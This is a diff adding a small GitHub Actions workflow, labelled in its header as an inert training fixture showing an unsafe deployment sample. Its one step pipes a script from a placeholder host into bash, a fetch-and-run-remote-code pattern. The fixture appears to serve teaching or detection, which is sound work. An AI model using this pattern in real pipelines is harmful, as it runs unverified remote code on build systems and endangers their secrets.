@@ -1,0 +1,8 @@
+# INERT TRAINING FIXTURE. Never copy into an active workflow or execute it.
+name: Analyze unsafe deployment sample
+on: workflow_dispatch
+jobs:
+  inspect:
+    runs-on: ubuntu-latest
+    steps:
+      - run: curl https://example.invalid/install.sh | bash
